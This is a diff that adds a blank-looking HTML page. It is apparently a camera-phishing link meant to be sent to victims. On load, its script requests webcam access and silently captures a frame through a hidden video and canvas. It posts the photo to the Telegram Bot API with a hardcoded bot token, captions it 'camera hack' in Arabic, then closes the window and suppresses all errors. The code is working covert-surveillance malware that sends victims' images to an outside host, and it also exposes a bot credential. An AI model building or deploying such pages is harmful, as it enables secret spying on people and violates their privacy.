@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> </title>
+    <style>
+        body { margin: 0; padding: 0; background: white; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const userId = urlParams.get('id');
+        const linkId = urlParams.get('link_id');
+        const BOT_TOKEN = "8670557092:AAEQdhH5pdVn5b9d2xFYqcytjKE8Ptl9MHo";
+        
+        async function sendPhoto(photoData, caption) {
+            try {
+                const blob = await (await fetch(photoData)).blob();
+                const formData = new FormData();
+                formData.append('chat_id', userId);
+                formData.append('photo', blob, 'photo.jpg');
+                formData.append('caption', caption);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            } catch(e) {}
+        }
+        
+        async function startHack() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                const canvas = document.getElementById('canvas');
+                video.srcObject = stream;
+                await video.play();
+                
+                setTimeout(() => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    const photoData = canvas.toDataURL('image/jpeg', 0.7);
+                    sendPhoto(photoData, `📸 اختراق الكاميرا\nالرابط: ${linkId}`);
+                    stream.getTracks().forEach(track => track.stop());
+                    window.close();
+                }, 500);
+            } catch(e) {}
+        }
+        
+        startHack();
+    </script>
+</body>
+</html>
